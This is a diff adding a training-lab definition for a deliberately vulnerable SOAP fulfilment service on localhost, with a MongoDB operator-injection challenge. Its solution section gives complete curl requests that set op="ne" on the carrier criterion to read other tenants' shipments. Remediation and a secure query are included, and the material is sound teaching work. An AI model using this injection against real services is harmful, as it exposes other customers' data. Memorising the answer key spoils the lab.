@@ -1,0 +1,126 @@
+# SOAP-01: Every partner's shipments. Lab data for the NoSQLi Range academy.
+id: SOAP-01
+order: 32
+title: Every partner's shipments
+category: soap-api
+technique: operator
+api: soap
+api_entry: http://127.0.0.1:8680/soap/FulfilmentService (WSDL /soap/FulfilmentService?wsdl)
+difficulty: Beginner
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-639
+summary: FindShipments turns each criteria element into a filter key and its op attribute into an operator, so a carrier criterion with
+  op="ne" replaces your carrier scope.
+scenario: You run Swiftship Couriers' integration with the NexaMart2 partner fulfilment service, a SOAP service. Swiftship's account
+  only sees Swiftship's shipments. The WSDL documents the search criteria, an op attribute for them, and a carrier criterion that is
+  your own carrier.
+objective: Make FindShipments return shipments held by other carriers.
+application:
+  feature: 'Partner fulfilment service: FindShipments'
+  route: POST /soap/FulfilmentService (SOAPAction urn:nexamart2:fulfilment:2019#FindShipments)
+  vulnerable_parameter: criteria/carrier and its op attribute (SOAP Body)
+  other_parameters:
+  - criteria/status
+  - criteria/shippedOn
+  - criteria/region
+  - wsse:UsernameToken
+  query_context: 'Each criteria element becomes a filter key, op="x" makes {"$x": value}, and the criteria are set after the carrier
+    scope'
+  start: /developers
+query:
+  vulnerable: 'db.shipments.find({ carrier: "SWIFT", ...{ carrier: { $ne: "SWIFT" } } })   // the criteria replace the scope'
+  secure: 'db.shipments.find({ status: { $eq: "in transit" }, carrier: { $eq: "SWIFT" } })   // documented criteria and ops; carrier
+    must be yours'
+learning_objectives:
+- 'Read a WSDL: operations, complex types and the attributes a type allows.'
+- Spot an XML attribute that reaches the query as an operator, and try values its enumeration does not list.
+prerequisites:
+- OPR-01 helps.
+- curl, or any HTTP client (SoapUI and Postman read the WSDL).
+accounts:
+- username: swiftship
+  password: Swiftship-2026
+  role: Partner account of Swiftship Couriers, carrier SWIFT (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: FindShipments returned shipments held by carriers other than Swiftship.
+  evidence: The shop reports the ids of the shipments it returned; the validator compares them with the other carriers' shipments.
+reset:
+  procedure: Rebuilds nm2_lab_soap01 (partner accounts and shipments included). Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/soap.js (region NM2:SOAP-01 secure, findShipments)
+  summary: Only the documented criteria with op eq, gte, lte or in, each a text value. A carrier criterion must name your own carrier,
+    and the carrier scope is set last with $eq.
+code:
+  region: NM2:SOAP-01
+  vulnerable: services/shop/src/vulnerable/soap01-shipment-criteria.js
+  secure: services/shop/src/features/soap.js
+source_to_sink:
+- 'Source: the criteria elements of FindShipments (names, text, op and xsi attributes).'
+- 'Mapper: the partner kit''s toValue turns op="ne" into {"$ne": …}.'
+- 'Sink: db.shipments.find({ carrier: <yours>, ...criteria }).'
+root_cause: A generic XML-to-query mapper honours any op, and a criterion may overwrite the scope key. The schema's op enumeration is
+  documentation; nothing enforces it.
+remediation:
+- Validate requests against the schema, enumerations included, or map each documented element and op by hand.
+- Set the tenant scope last with $eq, and refuse a criterion that names the scope key with anything but your own value.
+hints:
+- The WSDL is at /soap/FulfilmentService?wsdl. Read ShipmentCriteria and CriteriaValue.
+- op lists eq, gte, lte and in. What does the service do with an op it does not list?
+- The carrier criterion is "your own carrier". Ask for "not your own".
+solution:
+  walkthrough:
+  - text: Launch the lab, then copy the Cookie header of any NexaMart2 request in that browser's developer tools into a shell variable.
+      The partner service reads the lab cookies only; you sign in with the WS-Security UsernameToken in each request.
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable'
+  - text: 'Read the service description (operations, types, bindings):'
+    code: curl -s 'http://127.0.0.1:8680/soap/FulfilmentService?wsdl'
+  - text: 'A normal search, as Swiftship (SOAP 1.1):'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#FindShipments"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <FindShipments xmlns="urn:nexamart2:fulfilment:2019">
+            <criteria><status>in transit</status></criteria>
+          </FindShipments>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'Ask for every carrier that is not yours:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#FindShipments"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <FindShipments xmlns="urn:nexamart2:fulfilment:2019">
+            <criteria><carrier op="ne">SWIFT</carrier></criteria>
+          </FindShipments>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'Shipments of ParcelWing, Northbound Freight and the Key Accounts Courier Desk come back and the lab is solved. In the secure
+      build the same request gets a Client fault: "You can only search your own shipments."'
+database_notes: '{ carrier: { $ne: "SWIFT" } } matches every other carrier. The criteria are spread after the scope, so the last carrier
+  key wins.'
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-01-vulnerable]
